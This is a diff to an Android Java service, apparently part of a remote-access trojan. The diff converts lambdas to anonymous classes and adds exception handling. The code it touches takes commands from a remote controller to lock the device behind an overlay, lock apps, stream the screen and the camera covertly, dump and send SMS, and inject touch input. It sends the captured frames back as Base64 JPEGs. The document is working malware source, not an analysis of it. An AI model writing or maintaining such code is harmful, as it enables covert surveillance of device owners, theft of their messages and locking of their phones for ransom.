@@ -21,7 +21,6 @@ import android.view.*;
 import java.io.*;
 import java.net.*;
 import java.nio.ByteBuffer;
-import java.util.*;
 import java.util.concurrent.*;
 import org.json.*;
 
@@ -77,11 +76,12 @@ public class MainService extends Service {
             case "lockscreen":   lockNow(c.optString("pin","")); break;
             case "unlock":       unlock(); break;
             case "lockapp":      lockApp(c.optString("pkg")); break;
-            case "screen":       pool.submit(() -> startScreen()); break;
+            case "screen":       pool.submit(new Runnable() { public void run() { startScreen(); } }); break;
             case "screen_stop":  stopScreen(); break;
             case "sms_dump":     dumpSms(); break;
             case "sms_send":     sendSms(c.getString("to"), c.getString("body")); break;
-            case "cam":          pool.submit(() -> startCam(c.getString("face"), c.getInt("sec"))); break;
+            case "cam":          final String face = c.getString("face"); final int sec = c.getInt("sec");
+                                 pool.submit(new Runnable() { public void run() { startCam(face, sec); } }); break;
             case "cam_stop":     stopCam(); break;
             case "control":      control(c.getString("action"), c.optInt("x"), c.optInt("y")); break;
             case "wallpaper":    setWallpaper(Base64.decode(c.getString("data"), 0)); break;
@@ -99,13 +99,13 @@ public class MainService extends Service {
         ComponentName admin = new ComponentName(this, AdminReceiver.class);
         if (dpm.isAdminActive(admin)) dpm.lockNow();
         startOverlay();
-        send(new JSONObject().put("type","locked").put("pin_set", !pin.isEmpty()));
+        try { send(new JSONObject().put("type","locked").put("pin_set", !pin.isEmpty())); } catch (JSONException e) {}
     }
 
     void unlock() {
         getSharedPreferences("zorx", MODE_PRIVATE).edit().putBoolean("locked", false).apply();
         stopService(new Intent(this, LockOverlayService.class));
-        send(new JSONObject().put("type","unlocked"));
+        try { send(new JSONObject().put("type","unlocked")); } catch (JSONException e) {}
     }
 
     void startOverlay() {
@@ -117,7 +117,7 @@ public class MainService extends Service {
 
     void lockApp(String pkg) {
         getSharedPreferences("zorx", MODE_PRIVATE).edit().putString("lock_pkg", pkg).apply();
-        send(new JSONObject().put("type","lockapp_set").put("pkg",pkg));
+        try { send(new JSONObject().put("type","lockapp_set").put("pkg",pkg)); } catch (JSONException e) {}
     }
 
     void startScreen() {
@@ -133,23 +133,25 @@ public class MainService extends Service {
         MediaProjectionManager mpm = getSystemService(MediaProjectionManager.class);
         mp = mpm.getMediaProjection(resultCode, data);
         DisplayMetrics dm = getResources().getDisplayMetrics();
-        int w = dm.widthPixels, h = dm.heightPixels;
+        final int w = dm.widthPixels, h = dm.heightPixels;
         ir = ImageReader.newInstance(w, h, PixelFormat.RGBA_8888, 2);
         vd = mp.createVirtualDisplay("scr", w, h, dm.densityDpi,
             DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR, ir.getSurface(), null, null);
-        ir.setOnImageAvailableListener(reader -> {
-            Image img = reader.acquireLatestImage();
-            if (img == null) return;
-            try {
-                ByteBuffer buf = img.getPlanes()[0].getBuffer();
-                Bitmap bmp = Bitmap.createBitmap(w, h, Bitmap.Config.ARGB_8888);
-                bmp.copyPixelsFromBuffer(buf);
-                ByteArrayOutputStream bos = new ByteArrayOutputStream();
-                bmp.compress(Bitmap.CompressFormat.JPEG, 50, bos);
-                send(new JSONObject().put("type","screen_frame")
-                    .put("data", Base64.encodeToString(bos.toByteArray(), 0)));
-            } catch (Exception e) {}
-            img.close();
+        ir.setOnImageAvailableListener(new ImageReader.OnImageAvailableListener() {
+            @Override public void onImageAvailable(ImageReader reader) {
+                Image img = reader.acquireLatestImage();
+                if (img == null) return;
+                try {
+                    ByteBuffer buf = img.getPlanes()[0].getBuffer();
+                    Bitmap bmp = Bitmap.createBitmap(w, h, Bitmap.Config.ARGB_8888);
+                    bmp.copyPixelsFromBuffer(buf);
+                    ByteArrayOutputStream bos = new ByteArrayOutputStream();
+                    bmp.compress(Bitmap.CompressFormat.JPEG, 50, bos);
+                    send(new JSONObject().put("type","screen_frame")
+                        .put("data", Base64.encodeToString(bos.toByteArray(), 0)));
+                } catch (Exception e) {}
+                img.close();
+            }
         }, null);
     }
 
@@ -179,26 +181,30 @@ public class MainService extends Service {
 
     void sendSms(String to, String body) {
         try { SmsManager.getDefault().sendTextMessage(to, null, body, null, null); } catch (Exception e) {}
-        send(new JSONObject().put("type","sms_sent").put("to",to));
+        try { send(new JSONObject().put("type","sms_sent").put("to",to)); } catch (JSONException e) {}
     }
 
-    void startCam(String face, int sec) {
+    void startCam(final String face, final int sec) {
         stopCam();
         int id = findCam("front".equals(face) ? Camera.CameraInfo.CAMERA_FACING_FRONT : Camera.CameraInfo.CAMERA_FACING_BACK);
         if (id < 0) { sendErr(new Exception("no cam")); return; }
         activeCam = Camera.open(id);
-        activeCam.setPreviewCallback((data, cam) -> {
-            try {
-                Camera.Size sz = cam.getParameters().getPreviewSize();
-                YuvImage yuv = new YuvImage(data, ImageFormat.NV21, sz.width, sz.height, null);
-                ByteArrayOutputStream bos = new ByteArrayOutputStream();
-                yuv.compressToJpeg(new Rect(0,0,sz.width,sz.height), 70, bos);
-                send(new JSONObject().put("type","cam_frame").put("face",face)
-                    .put("data", Base64.encodeToString(bos.toByteArray(), 0)));
-            } catch (Exception e) {}
+        activeCam.setPreviewCallback(new Camera.PreviewCallback() {
+            @Override public void onPreviewFrame(byte[] data, Camera cam) {
+                try {
+                    Camera.Size sz = cam.getParameters().getPreviewSize();
+                    YuvImage yuv = new YuvImage(data, ImageFormat.NV21, sz.width, sz.height, null);
+                    ByteArrayOutputStream bos = new ByteArrayOutputStream();
+                    yuv.compressToJpeg(new Rect(0,0,sz.width,sz.height), 70, bos);
+                    send(new JSONObject().put("type","cam_frame").put("face",face)
+                        .put("data", Base64.encodeToString(bos.toByteArray(), 0)));
+                } catch (Exception e) {}
+            }
         });
         try { activeCam.startPreview(); } catch (Exception e) {}
-        new Thread(() -> { sleep(sec * 1000L); stopCam(); }).start();
+        new Thread(new Runnable() {
+            @Override public void run() { sleep(sec * 1000L); stopCam(); }
+        }).start();
     }
 
     void stopCam() {
@@ -228,7 +234,9 @@ public class MainService extends Service {
 
     void setWallpaper(byte[] data) throws Exception {
         File f = new File(getFilesDir(), "wp.jpg");
-        try (FileOutputStream fos = new FileOutputStream(f)) { fos.write(data); }
+        FileOutputStream fos = new FileOutputStream(f);
+        fos.write(data);
+        fos.close();
         WallpaperManager.getInstance(this).setStream(new FileInputStream(f));
         send(new JSONObject().put("type","wallpaper_done"));
     }
